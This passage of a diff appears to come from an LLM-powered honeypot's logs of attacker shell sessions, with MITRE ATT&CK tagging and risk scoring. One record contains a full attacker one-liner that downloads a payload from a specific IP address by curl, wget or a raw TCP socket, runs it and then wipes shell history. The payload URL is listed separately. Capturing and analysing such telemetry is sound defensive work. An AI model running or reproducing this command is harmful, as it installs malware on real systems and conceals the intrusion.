-        "LlmModel": "openai/gpt-6.1-terra",
-        "ResponseSource": "llm",
-        "HallucinationFeedback": false,
-        "StandardErrorRatio": 0,
-        "SemanticDrift": 0,
-        "TuringMultiplier": 0.28,
-        "MitreAttackTechniques": [
-          "Execution"
-        ],
-        "MitreTechnique": "T1059.004 Unix Shell",
-        "InferredObjective": "Interactive shell command execution and environment probing"
-      },
-      {
-        "Sequence": 32,
-        "ChannelId": "81b64d93-bd91-451f-b8da-92b3c86c0353",
-        "ExchangeId": "08d4a58478af4c3f:000008",
-        "MessageNumber": 8,
-        "ShellMessageNumber": 1,
-        "Command": "curl -sSL http://103.160.59.94:28816/CZRmrtxnrNONBXhwfFeqjNfBrliNaShG -o ~/.sysmonitor 2\u003E/dev/null || wget -qO ~/.sysmonitor http://103.160.59.94:28816/CZRmrtxnrNONBXhwfFeqjNfBrliNaShG 2\u003E/dev/null || { exec 3\u003C\u003E/dev/tcp/103.160.59.94/28816 \u0026\u0026 echo -e \u0022GET /CZRmrtxnrNONBXhwfFeqjNfBrliNaShG HTTP/1.1\\r\\nHost: 103.160.59.94\\r\\nConnection: close\\r\\n\\r\\n\u0022 \u003E\u00263 \u0026\u0026 cat \u003C\u00263 | sed \u00221,/^\\r$/d\u0022 \u003E ~/.sysmonitor; }; chmod \u002Bx ~/.sysmonitor \u0026\u0026 ~/.sysmonitor \u0026\u0026 history -c \u0026\u0026 history -w",
-        "Timestamp": "2026-11-12T06:51:44.7497051Z",
-        "CommandSequenceLatencyMs": 6,
-        "ActorAutomationHint": "scripted",
-        "DeliveryChannel": "exec",
-        "DiscoveryDepthScore": 0,
-        "PersistenceVector": "none",
-        "PayloadUrls": [
-          "http://103.160.59.94:28816/CZRmrtxnrNONBXhwfFeqjNfBrliNaShG"
-        ],
-        "EgressTargets": [
-          "-sSL",
-          "-qO"
-        ],
-        "TunnelingIntent": "none",
-        "PersonaBreakoutAttempt": false,
-        "ReconnaissanceProbe": "none",
-        "SemanticComplexity": 85,
-        "AssetValuePerceptionScore": 26,
-        "HasResponse": true,
-        "ResponseTimestamp": "2026-11-12T06:51:44.7559141Z",
-        "Response": "",
-        "ResponseDurationMs": 0,
-        "PromptTokens": 0,
-        "CompletionTokens": 0,
-        "BlockedOperation": false,
-        "FailedCommand": false,
-        "LlmModel": "openai/gpt-6.1-terra",
-        "ResponseSource": "cache",
-        "HallucinationFeedback": false,
-        "StandardErrorRatio": 0,
-        "SemanticDrift": 0,
-        "TuringMultiplier": 0.2,
-        "MitreAttackTechniques": [
-          "Execution",
-          "Command and Control"
-        ],
-        "MitreTechnique": "T1105 Ingress Tool Transfer",
-        "InferredObjective": "Stage and launch detached background malware loader via HTTP or raw TCP socket"
-      }
-    ],
-    "TacticsObserved": [
-      "Execution",
-      "Discovery",
-      "Command and Control"
-    ],
-    "PayloadUrls": [
-      "http://103.160.59.94:28816/CZRmrtxnrNONBXhwfFeqjNfBrliNaShG"
-    ],
-    "PersistenceVectors": [],
-    "RiskScore": 76
   }
 ]
